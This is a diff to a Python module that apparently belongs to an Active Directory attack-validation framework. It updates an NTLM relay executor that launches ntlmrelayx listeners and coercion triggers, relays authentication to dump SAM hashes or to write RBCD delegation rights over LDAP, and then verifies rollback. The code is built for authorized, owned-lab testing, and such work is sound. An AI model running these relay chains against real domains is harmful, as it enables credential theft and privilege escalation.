@@ -11,15 +11,11 @@ ntlmrelayx listener + coercion-trigger chain on the ADR-001
   stream (with successful relay-auth and dump-start markers) -> terminal ``replication_dump``,
   **READ-ONLY** (no AD write, no rollback).
 
-* ``ldap_rbcd`` -- relay to LDAP and write RBCD on the target:
-      impacket-ntlmrelayx -t ldap://<relay_target> --delegate-access -smb2support
-  poll for the RBCD-write marker -> terminal ``rbcd_access``. This **mutates** AD
-  (``mutation.applied = True``), so it performs a VERIFIED rollback (``impacket-rbcd
-  -action flush`` + a positive read-back confirming the SD is cleared, reusing the
-  RBCD executor's flush+read-verify pattern). Per the ADR-002 review addendum the
-  rollback must be VERIFIED or the chain scores ``inconclusive`` -- the scorer's
-  ``is_mutating`` fires on the ``rbcd_access`` terminal kind regardless of the
-  facet's ``mutating:false``.
+* ``ldap_rbcd`` -- relay WebDAV NTLM over HTTP to LDAP. An explicit, existing
+  delegate account prevents ntlmrelayx from creating a new computer. A raw LDAP
+  preflight requires the coerced computer's RBCD attribute to be absent. The
+  successful write is restored by deleting that attribute and reading it back.
+  Unreadable or populated baselines stop before the listener starts.
 
 Terminal: ``replication_dump`` (smb_sam) or ``rbcd_access`` (ldap_rbcd) -- both are
 acceptable for the NTLM-RELAY facet. Only ``action_succeeded`` is positive;
@@ -27,7 +23,8 @@ acceptable for the NTLM-RELAY facet. Only ``action_succeeded`` is positive;
 coercion, no session, and partial signals retain distinct incomplete outcomes.
 
 The SMB SAM mode has an owned-lab, independently scored CLI handoff proof.
-The LDAP RBCD mode remains unverified and ineligible for automatic execution.
+The LDAP RBCD mode has an independently scored ordinary CLI proof on an owned
+AD lab with a verified absent baseline, RBCD write, rollback, and fixture cleanup.
 
 Secrets rule: relayed SAM records are parsed from a loot file or private
 listener stream and stored with host-local scope. No hash / SD content reaches
@@ -37,8 +34,9 @@ Scoring identity (the operator-supplied proof-truth facet): NTLM-RELAY keys on
 ``{host_id}`` for operator-supplied hosts. ``target_identity`` resolves the
 (overridable) ``relay_target`` host through ``config.host_aliases``.
 
-UNVERIFIED ASSUMPTIONS for LDAP RBCD: its listener invocation, RBCD-write
-marker, flush, and empty read-back markers still require owned-lab proof.
+The operator must supply a DNS name resolving to this listener from the coerced
+host, a reachable HTTP port, an existing delegate account, and a rollback
+identity with permission to remove the RBCD attribute.
 """
 from __future__ import annotations
 
@@ -55,11 +53,12 @@ from .base import (SecretReveal, ValidationExecutor, ExecutorContext, StepRecord
                    redact_argv)
 from .process_manager import poll_for_capture
 from .coercion import COERCION_METHODS, coercion_trigger_argv
+from .relay_rbcd import read_absent, restore_absent
 
 
 RELAY_MODES = ("smb_sam", "ldap_rbcd")
 # Recipe readiness belongs to the selected mode, not the technique name.
-MODE_PROVEN = {"smb_sam": True, "ldap_rbcd": False}
+MODE_PROVEN = {"smb_sam": True, "ldap_rbcd": True}
 
 
 def external_listener_spec() -> ParamSpec:
@@ -70,11 +69,14 @@ def external_listener_spec() -> ParamSpec:
         rationale="Dispatch coercion to the operator's listener; the operator holds the result.")
 
 
-def external_listener_argv(relay_target, mode, lootdir, endpoint, *, action="", shell_cmd=""):
+def external_listener_argv(relay_target, mode, lootdir, endpoint, *, action="", shell_cmd="",
+                           delegate_from="", http_port=80):
     """Exact operator invocation; no listener is started by this helper."""
     if mode == "ldap_rbcd":
         argv = ["impacket-ntlmrelayx", "-t", f"ldap://{relay_target}",
-                "--delegate-access", "-smb2support"]
+                "--delegate-access", "--escalate-user", delegate_from,
+                "--no-dump", "--no-da", "--no-acl", "--no-smb-server",
+                "--http-port", str(http_port)]
     else:
         argv = ["impacket-ntlmrelayx", "-t", f"smb://{relay_target}", "-smb2support"]
         if action == "shell":
@@ -83,20 +85,26 @@ def external_listener_argv(relay_target, mode, lootdir, endpoint, *, action="", 
             argv += ["-socks"]
         else:
             argv += ["-l", str(lootdir)]
-    argv += ["--no-http-server", "--no-wcf-server", "--no-raw-server",
+    if mode != "ldap_rbcd":
+        argv += ["--no-http-server"]
+    argv += ["--no-wcf-server", "--no-raw-server",
              "--no-rpc-server", "--no-winrm-server", "--no-mssql-server", "--no-rdp-server"]
     host, sep, port = endpoint.rpartition(":")
-    if host and sep and port.isdecimal():
+    if mode != "ldap_rbcd" and host and sep and port.isdecimal():
         argv += ["--smb-port", port]
     return argv
 
 
 def external_relay_preview(ctx, relay_target, mode, victim, endpoint, *,
-                           method="auto", action="", shell_cmd="") -> list[str]:
+                           method="auto", action="", shell_cmd="",
+                           delegate_from="", http_port=80) -> list[str]:
     listener = external_listener_argv(
         relay_target, mode, Path(ctx.output_dir) / "loot", endpoint,
-        action=action, shell_cmd=shell_cmd)
-    trigger = coercion_trigger_argv(method, victim, endpoint, ctx.config)
+        action=action, shell_cmd=shell_cmd,
+        delegate_from=delegate_from, http_port=http_port)
+    trigger = coercion_trigger_argv(
+        method, victim, endpoint, ctx.config,
+        auth_type="http" if mode == "ldap_rbcd" else "smb", http_port=http_port)
     preview = [f"Run on operator listener {endpoint}: {shlex.join(listener)}",
                "Fire coercion: " + shlex.join(redact_argv(trigger)),
                "Operator ntlmrelayx performs the action and holds the result; dispatch is not proof."]
@@ -105,14 +113,16 @@ def external_relay_preview(ctx, relay_target, mode, victim, endpoint, *,
     return preview
 
 
-def dispatch_external_coercion(ctx, victim, endpoint, method="auto"):
+def dispatch_external_coercion(ctx, victim, endpoint, method="auto", *,
+                               auth_type="smb", http_port=80):
     """Fire once without starting, reading or stopping an in-process listener.
 
     Tool output stays runtime-only, including errors; only a fixed classification
     and public identifiers can reach the receipt.
     """
     Path(ctx.output_dir).mkdir(parents=True, exist_ok=True)
-    argv = coercion_trigger_argv(method, victim, endpoint, ctx.config)
+    argv = coercion_trigger_argv(method, victim, endpoint, ctx.config,
+                                 auth_type=auth_type, http_port=http_port)
     res = ctx.runner.run(argv, timeout=ctx.config.tool_timeout_s, cwd=str(ctx.output_dir))
     fired = not (res.timed_out or res.error)
     steps = [StepRecord(name="external_listener", ok=True, note=f"Operator endpoint {endpoint}"),
@@ -125,7 +135,7 @@ def external_dispatch_predicate(endpoint):
     return (f"Coercion was fired toward the operator's external listener {endpoint}; "
             "the operator's ntlmrelayx performs the action and holds the result")
 
-# ---- UNVERIFIED output / artifact markers (see module docstring) --------------
+# ---- listener output / artifact markers --------------------------------------
 _RE_AUTH_LANDED = re.compile(
     r"(Authenticating against (?:ldap|smb)://|"
     r"Authenticating connection from [^\r\n]+ against (?:ldap|smb)://|"
@@ -134,7 +144,7 @@ _RE_AUTH_LANDED = re.compile(
 _RE_RELAY_AUTH_FAILED = re.compile(
     r"Authenticating[^\r\n]+(?:ldap|smb)://[^\r\n]+\bFAILED\b", re.I)
 _RE_RELAY_AUTH_SUCCEEDED = re.compile(
-    r"Authenticating[^\r\n]+smb://[^\r\n]+\bSUCCEED\b", re.I)
+    r"Authenticating[^\r\n]+(?:smb|ldap)://[^\r\n]+\bSUCCEED\b", re.I)
 _RE_SAM_DUMP_STARTED = re.compile(r"Dumping (?:local )?SAM hashes", re.I)
 # Incomplete progress signals cannot establish a relayed session or a negative.
 _RE_PARTIAL_SIGNAL = re.compile(
@@ -146,16 +156,6 @@ _RE_RELAY_RBCD_OK = re.compile(
     r"Enabled delegation to the target|wrote .*AllowedToActOnBehalfOf|"
     r"rbcd.*(written|added))", re.I)
 # impacket-rbcd -action flush success marker.
-_RE_RBCD_FLUSH_OK = re.compile(
-    r"(Delegation rights flushed|rights (modified|updated) successfully)", re.I)
-# impacket-rbcd -action read positive header (the read actually returned the SD).
-_RE_RBCD_READ_HEADER = re.compile(
-    r"(allowed to act on behalf|Accounts allowed to act)", re.I)
-# impacket-rbcd -action read: the SD is now empty / cleared (positive confirmation).
-_RE_RBCD_EMPTY = re.compile(
-    r"(has no entries|no accounts? allowed|is empty|Attribute .* is empty)", re.I)
-
-
 def _short_name(host: str) -> str:
     return (host or "").split(".", 1)[0]
 
@@ -166,15 +166,30 @@ class NTLMRelayExecutor(ValidationExecutor):
     technique_class = "relay"
     terminal_kind = "replication_dump"   # smb_sam default; ldap_rbcd -> rbcd_access
     mutating = False                     # smb_sam read-only; ldap_rbcd sets mutation.applied
-    verified_recipe = False   # no claim that every mode has been proved
-    recipe_ref = ("#66146 C2 NTLM-RELAY = ntlmrelayx listener + coercion -> relay; "
+    verified_recipe = True    # both in-process modes have independently scored lab proofs
+    recipe_ref = ("NTLM-RELAY = ntlmrelayx listener + coercion -> relay; "
                   "smb_sam: -t smb:// -l <loot> -> complete SAM records from "
                   "loot or private listener output (replication_dump, read); "
-                  "ldap_rbcd: -t ldap:// --delegate-access -> RBCD write (rbcd_access, "
-                  "MUTATING -> verified flush rollback) (recipe-known, NOT lab-proven)")
+                  "ldap_rbcd: HTTP WebDAV -> LDAP --delegate-access with existing account "
+                  "-> RBCD write on coerced computer -> verified attribute restoration")
+
+    def mutating_for(self, params: dict[str, ParamValue]) -> bool:
+        return values(params).get("mode") == "ldap_rbcd"
 
     def verified_recipe_for(self, params: dict[str, ParamValue]) -> bool:
-        return MODE_PROVEN.get(values(params).get("mode"), False)
+        v = values(params)
+        mode = v.get("mode")
+        if mode == "ldap_rbcd":
+            delegate = str(v.get("delegate_from") or "")
+            callback = str(v.get("callback_name") or "")
+            victim = str(v.get("victim_dc") or "")
+            return bool(MODE_PROVEN[mode]
+                        and re.fullmatch(r"[A-Za-z0-9][A-Za-z0-9._-]{0,19}\$?", delegate)
+                        and re.fullmatch(r"[A-Za-z0-9][A-Za-z0-9.-]{0,252}", callback)
+                        and not re.fullmatch(r"(?:\d{1,3}\.){3}\d{1,3}", callback)
+                        and victim and not re.fullmatch(r"(?:\d{1,3}\.){3}\d{1,3}", victim)
+                        and not v.get("external_listener"))
+        return MODE_PROVEN.get(mode, False)
 
     # ---------------------------------------------------------------- params
     def param_specs(self, ctx: ExecutorContext, finding) -> list[ParamSpec]:
@@ -222,6 +237,28 @@ class NTLMRelayExecutor(ValidationExecutor):
                 rationale="Coercer multiplexer by default (research 3.3).",
                 choices=list(COERCION_METHODS),
             ),
+            ParamSpec(
+                name="delegate_from", kind="free", recommended="", required=False,
+                description="Existing account to grant RBCD access to in ldap_rbcd mode. "
+                            "Required for that mode; ntlmrelayx will not create an account.",
+                rationale="The operator's controlled principal for the relay write.",
+                validator=lambda value: (None if not value or re.fullmatch(
+                    r"[A-Za-z0-9][A-Za-z0-9._-]{0,19}\$?", str(value))
+                    else "expected a bare sAMAccountName"),
+            ),
+            ParamSpec(
+                name="callback_name", kind="target_host", recommended="", required=False,
+                description="DNS name that the coerced host resolves to the HTTP listener. "
+                            "Required for ldap_rbcd; an IP literal may not send NTLM.",
+                rationale="Operator-supplied listener DNS name, with no lab default.",
+            ),
+            ParamSpec(
+                name="http_port", kind="free", recommended="80", required=False,
+                description="Reachable HTTP listener port for ldap_rbcd WebDAV coercion.",
+                rationale="80 is the standard WebDAV HTTP port; override for scope routing.",
+                validator=lambda value: (None if str(value).isdecimal()
+                    and 1 <= int(value) <= 65535 else "expected a TCP port 1-65535"),
+            ),
             external_listener_spec(),
         ]
 
@@ -239,14 +276,23 @@ class NTLMRelayExecutor(ValidationExecutor):
         if v.get("external_listener"):
             return external_relay_preview(
                 ctx, relay, mode, v.get("victim_dc") or relay,
-                v["external_listener"], method=v.get("method") or "auto")
+                (v.get("callback_name") or v["external_listener"])
+                if mode == "ldap_rbcd" else v["external_listener"],
+                method=v.get("method") or "auto",
+                delegate_from=v.get("delegate_from") or "",
+                http_port=int(v.get("http_port") or 80))
         if mode == "ldap_rbcd":
             return [
-                f"start ntlmrelayx -t ldap://{relay} --delegate-access on {listener}",
-                f"coerce ({v['method']}) {v['victim_dc']} -> {listener}",
-                "poll listener for the RBCD-write marker (rbcd_access)",
-                f"ROLLBACK (MUTATING): impacket-rbcd -delegate-to {_short_name(relay)}$ "
-                "-action flush ; read-back confirms SD cleared",
+                f"read raw RBCD attribute on {_short_name(v['victim_dc'])}$; "
+                "require verified absence and a rollback-capable operator identity",
+                f"start HTTP-only ntlmrelayx -t ldap://{relay} --delegate-access "
+                f"--escalate-user {v.get('delegate_from') or '<required>'} "
+                f"--http-port {v.get('http_port') or 80} on {listener}",
+                f"WebDAV coerce ({v['method']}) {v['victim_dc']} -> "
+                f"{v.get('callback_name') or '<required DNS name>'}",
+                "poll for successful LDAP relay and RBCD-write marker (rbcd_access)",
+                f"ROLLBACK: delete {_short_name(v['victim_dc'])}$ RBCD attribute; "
+                "verify raw LDAP absence",
             ]
         return [
             f"start ntlmrelayx -t smb://{relay} -l <lootdir> on {listener}",
@@ -255,19 +301,6 @@ class NTLMRelayExecutor(ValidationExecutor):
             "(replication_dump; read-only, no rollback)",
             "stop listener",
         ]
-
-    # ---------------------------------------------------------------- auth argv
-    def _op_auth_target(self, cfg) -> tuple[str, list[str]]:
-        """Operator's own auth for the rollback: (``domain/user[:pass]``, hash flags)."""
-        target = f"{cfg.domain}/{cfg.username or ''}"
-        extra: list[str] = []
-        if cfg.nt_hash:
-            extra = ["-hashes", cfg.nt_hash]
-        elif cfg.aes_key:
-            extra = ["-aesKey", cfg.aes_key]
-        elif cfg.password is not None:
-            target += f":{cfg.password}"
-        return target, extra
 
     # ---------------------------------------------------------------- execute
     def revealed_secrets(self, artifact: dict) -> list[SecretReveal]:
@@ -315,11 +348,36 @@ class NTLMRelayExecutor(ValidationExecutor):
             gate["classifier"] = "approved"
             gate["op"] = "relay"
 
+        delegate_from = v.get("delegate_from") or ""
+        callback_name = v.get("callback_name") or ""
+        http_port = int(v.get("http_port") or 80)
+        coerced_account = f"{_short_name(victim_dc).upper()}$"
+        if mode == "ldap_rbcd":
+            if (not delegate_from or not callback_name
+                    or re.fullmatch(r"(?:\d{1,3}\.){3}\d{1,3}", callback_name)
+                    or re.fullmatch(r"(?:\d{1,3}\.){3}\d{1,3}", victim_dc)):
+                errors.append("ldap_rbcd_requires_delegate_and_callback_name")
+                return finish_artifact(steps, gate, mutation, None, False, errors)
+            if cfg.retain_access:
+                errors.append("ldap_rbcd_retention_unavailable")
+                return finish_artifact(steps, gate, mutation, None, False, errors)
+            baseline_absent = read_absent(ctx, coerced_account)
+            record("baseline_coerced_rbcd", ["bloodyAD", "get", "object", coerced_account],
+                   RunResult(returncode=0 if baseline_absent is not None else 1),
+                   baseline_absent is True)
+            if baseline_absent is not True:
+                errors.append("ldap_rbcd_baseline_populated" if baseline_absent is False
+                              else "ldap_rbcd_baseline_unreadable")
+                return finish_artifact(steps, gate, mutation, None, False, errors)
+
         if v.get("external_listener"):
+            endpoint = callback_name if mode == "ldap_rbcd" else v["external_listener"]
             steps, classification = dispatch_external_coercion(
-                ctx, victim_dc, v["external_listener"], method)
+                ctx, victim_dc, endpoint, method,
+                auth_type="http" if mode == "ldap_rbcd" else "smb",
+                http_port=http_port)
             terminal_fact = self._terminal_fact(
-                cfg, relay_target, mode, classification, v["external_listener"])
+                cfg, relay_target, mode, classification, endpoint)
             return finish_artifact(steps, gate, mutation, terminal_fact, False, [classification])
 
         if not listener_host:
@@ -328,11 +386,14 @@ class NTLMRelayExecutor(ValidationExecutor):
             errors.append("listener_address_unavailable")
             return finish_artifact(steps, gate, mutation, None, False, errors)
 
-        # 1) start the ntlmrelayx listener (non-blocking). UNVERIFIED invocation.
+        # 1) start the ntlmrelayx listener (non-blocking).
         if mode == "ldap_rbcd":
+            ctx._pending_teardown = {"rbcd_account": coerced_account}
             listener_argv = ["impacket-ntlmrelayx", "-t", f"ldap://{relay_target}",
-                             "--delegate-access", "-smb2support",
-                             "--no-http-server", "--no-wcf-server", "--no-raw-server",
+                             "--delegate-access", "--escalate-user", delegate_from,
+                             "--no-dump", "--no-da", "--no-acl", "--no-smb-server",
+                             "--http-port", str(http_port),
+                             "--no-wcf-server", "--no-raw-server",
                              "--no-rpc-server", "--no-winrm-server", "--no-mssql-server",
                              "--no-rdp-server"]
         else:
@@ -378,7 +439,11 @@ class NTLMRelayExecutor(ValidationExecutor):
 
         # 2) fire the coercion trigger (synchronous) to feed the listener.
         try:
-            trig_argv = coercion_trigger_argv(method, victim_dc, listener_host, cfg)
+            trig_argv = coercion_trigger_argv(
+                method, victim_dc,
+                callback_name if mode == "ldap_rbcd" else listener_host, cfg,
+                auth_type="http" if mode == "ldap_rbcd" else "smb",
+                http_port=http_port)
             res = ctx.runner.run(trig_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
             fired = not (res.timed_out or res.error)
             record("coerce_trigger", trig_argv, res, fired,
@@ -386,7 +451,8 @@ class NTLMRelayExecutor(ValidationExecutor):
 
             # 3) poll for the mode-specific success (loot artifact / RBCD marker).
             if mode == "ldap_rbcd":
-                success = lambda out: bool(_RE_RELAY_RBCD_OK.search(out))
+                success = lambda out: bool(_RE_RELAY_RBCD_OK.search(out)
+                                           and _RE_RELAY_AUTH_SUCCEEDED.search(out))
             else:
                 success = capture_sam
             output, captured = poll_for_capture(
@@ -398,7 +464,8 @@ class NTLMRelayExecutor(ValidationExecutor):
             final_out = ctx.proc_manager.stop(handle)
 
         output = output + "\n" + final_out  # runtime only; never serialized
-        captured = captured or (bool(_RE_RELAY_RBCD_OK.search(output))
+        write_observed = bool(_RE_RELAY_RBCD_OK.search(output))
+        captured = captured or (bool(write_observed and _RE_RELAY_AUTH_SUCCEEDED.search(output))
                                 if mode == "ldap_rbcd" else capture_sam(output))
         if not fired:
             classification = "coerce_not_fired"
@@ -417,6 +484,7 @@ class NTLMRelayExecutor(ValidationExecutor):
 
         if mode == "ldap_rbcd":
             return self._finish_ldap_rbcd(ctx, cfg, v, relay_target, captured,
+                                          write_observed, coerced_account,
                                           steps, errors, gate, mutation, record,
                                           classification)
 
@@ -452,51 +520,49 @@ class NTLMRelayExecutor(ValidationExecutor):
 
     # ------------------------------------------------- ldap_rbcd finish + rollback
     def _finish_ldap_rbcd(self, ctx, cfg, v, relay_target, captured,
+                          write_observed, coerced_account,
                           steps, errors, gate, mutation, record, classification) -> dict:
         record("relay_rbcd_write", ["impacket-ntlmrelayx", "--delegate-access"],
-               RunResult(returncode=None), captured,
-               note="RBCD written via relay" if captured else "no RBCD write captured")
-        if not captured:
+               RunResult(returncode=None), write_observed,
+               note="RBCD write observed" if write_observed else "no RBCD write observed")
+        if not write_observed:
+            # A listener marker may be missed, but the pre-registered teardown
+            # remains until a fresh raw LDAP read proves the baseline unchanged.
+            if read_absent(ctx, coerced_account) is True:
+                ctx._pending_teardown = None
+                terminal_fact = self._terminal_fact(cfg, relay_target, "ldap_rbcd", classification)
+                return self._artifact(steps, gate, mutation, terminal_fact, False, errors)
+            mutation["applied"] = True
+            rollback = self.teardown(ctx, {"rbcd_account": coerced_account})
+            mutation["rollback"] = rollback
+            mutation["dirty"] = rollback["verified"] is not True
+            if mutation["dirty"]:
+                errors.append("rollback_unverified")
             terminal_fact = self._terminal_fact(cfg, relay_target, "ldap_rbcd", classification)
             return self._artifact(steps, gate, mutation, terminal_fact, False, errors)
 
-        # The relay WROTE RBCD on the target -> AD mutated -> verified rollback.
+        # The relay WROTE RBCD on the coerced computer -> verified restoration.
         mutation["applied"] = True
-        vsam = _short_name(relay_target)
-        dc = cfg.dc_ip
-        op_target, op_extra = self._op_auth_target(cfg)
-        if ctx.authorizer.authorize("rollback", {"delegate_to": f"{vsam}$"}) == "denied":
-            errors.append("gate_denied:rollback")
-            return self._artifact(steps, gate, mutation, None, False, errors)
-        mutation["rollback"]["performed"] = True
-        mutation["rollback"]["method"] = "ntlmrelayx RBCD via relay; rbcd -action flush + read-back verify"
-
-        flush_argv = ["impacket-rbcd", "-delegate-to", f"{vsam}$", "-action", "flush",
-                      "-dc-ip", dc, *op_extra, op_target]
-        res = ctx.runner.run(flush_argv, timeout=cfg.tool_timeout_s)
-        flush_ok = bool(_RE_RBCD_FLUSH_OK.search(res.stdout or ""))
-        record("rollback_rbcd_flush", flush_argv, res, flush_ok)
-
-        read_argv = ["impacket-rbcd", "-delegate-to", f"{vsam}$", "-action", "read",
-                     "-dc-ip", dc, *op_extra, op_target]
-        res = ctx.runner.run(read_argv, timeout=cfg.tool_timeout_s)
-        read_out = res.stdout or ""
-        # Positive confirmation the SD is cleared: the read SUCCEEDED (header marker)
-        # AND reports an empty SD. A transport-failed/empty read must not pass
-        # vacuously (ADR-002 D3 / review addendum).
-        cleared = bool(_RE_RBCD_READ_HEADER.search(read_out)) and bool(_RE_RBCD_EMPTY.search(read_out))
-        record("rollback_verify_read", read_argv, res, cleared,
-               note="SD cleared" if cleared else "SD not confirmed cleared")
-
-        mutation["rollback"]["verified"] = bool(flush_ok and cleared)
-        if not mutation["rollback"]["verified"]:
+        rollback = self.teardown(ctx, {"rbcd_account": coerced_account})
+        mutation["rollback"] = rollback
+        mutation["dirty"] = rollback["verified"] is not True
+        record("rollback_rbcd_restore", ["bloodyAD", "set", "object", coerced_account],
+               RunResult(returncode=0 if rollback["verified"] else 1),
+               rollback["verified"] is True)
+        if mutation["dirty"]:
             errors.append("rollback_unverified")
+        else:
+            ctx._pending_teardown = None
 
         terminal_fact = self._terminal_fact(cfg, relay_target, "ldap_rbcd", classification)
         # Complete = relay wrote RBCD AND the rollback was performed (its verification
         # is scored by the rollback guard, not a completeness condition).
-        complete = mutation["rollback"]["performed"] and classification == "action_succeeded"
+        complete = (mutation["rollback"]["performed"]
+                    and classification == "action_succeeded")
         return self._artifact(steps, gate, mutation, terminal_fact, complete, errors)
+
+    def teardown(self, ctx: ExecutorContext, obligation: dict) -> dict:
+        return restore_absent(ctx, obligation["rbcd_account"])
 
     @staticmethod
     def _artifact(steps, gate, mutation, terminal_fact, complete, errors) -> dict:
